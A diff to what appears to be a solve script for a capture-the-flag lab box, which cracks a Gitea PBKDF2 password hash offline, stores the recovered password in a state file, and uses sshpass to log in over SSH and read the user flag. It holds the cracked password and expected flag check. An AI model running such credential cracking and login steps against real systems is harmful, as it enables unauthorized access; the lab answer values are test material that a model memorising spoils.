@@ -1,5 +1,5 @@
 from __future__ import annotations
-import hashlib, os, sqlite3, subprocess, tempfile
+import hashlib, os, pathlib, sqlite3, subprocess, tempfile
 from urllib.parse import urlparse, parse_qs
 import requests
 TARGET=os.environ.get("TARGET_URL","http://titanic-target")
@@ -45,6 +45,11 @@ def main():
             recovered=candidate
             break
     assert recovered=="25282528","Gitea password hash did not match the offline candidate list"
+    state=pathlib.Path("/state")
+    if state.is_dir():
+        credential=state/"developer-password"
+        credential.write_text(recovered+"\\n",encoding="utf-8")
+        credential.chmod(0o600)
     print("PASS: offline Gitea PBKDF2 password recovery",flush=True)
     ssh=run(["sshpass","-p",recovered,"ssh",*SSH_OPTS,f"developer@{SSH_HOST}","cat /home/developer/user.txt"])
     assert ssh.stdout.strip()==EXPECTED_USER
